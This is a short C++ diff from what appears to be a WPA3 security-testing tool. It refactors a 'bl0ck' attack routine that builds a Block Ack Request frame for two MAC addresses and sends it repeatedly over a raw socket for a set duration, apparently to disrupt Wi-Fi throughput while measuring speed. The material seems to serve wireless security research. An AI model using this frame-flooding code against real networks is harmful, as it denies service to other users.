@@ -10,7 +10,6 @@
 namespace wpa3_tester::test_monitor_bl0ck{
 using namespace std;
 using namespace filesystem;
-using namespace Tins;
 using namespace chrono;
 void speed_observation_start(RunStatus &rs){
 	const MacAddr rx_mac = rs.get_actor("receiver").get(SK::mac);
@@ -32,12 +31,11 @@ void run_attack(RunStatus &rs){
 	speed_observation_start(rs);
 	auto [fd, addr] = bl0ck_attack::get_unblocking_socket(rs.get_actor("transceiver").get(SK::iface));
 	this_thread::sleep_for(seconds(att_cfg.at("sleep_before_sec").get<int>()));
-	RadioTap block_frame = bl0ck_attack::get_BAR_frame(rx_mac, tx_mac);
-	const auto bytes = block_frame.serialize();
+	const frame_raw_t block_frame = bl0ck_attack::get_BAR_frame(rx_mac, tx_mac);
 	const auto end_time = steady_clock::now() + seconds(duration_sec);
 	while(steady_clock::now() < end_time) {
 		for(int i = 0; i < frame_in_batch; ++i)
-			sendto(fd, bytes.data(), bytes.size(), MSG_DONTWAIT,
+			sendto(fd, block_frame.data(), block_frame.size(), MSG_DONTWAIT,
 				   reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
 		this_thread::sleep_for(milliseconds(ms_interval));
 	}
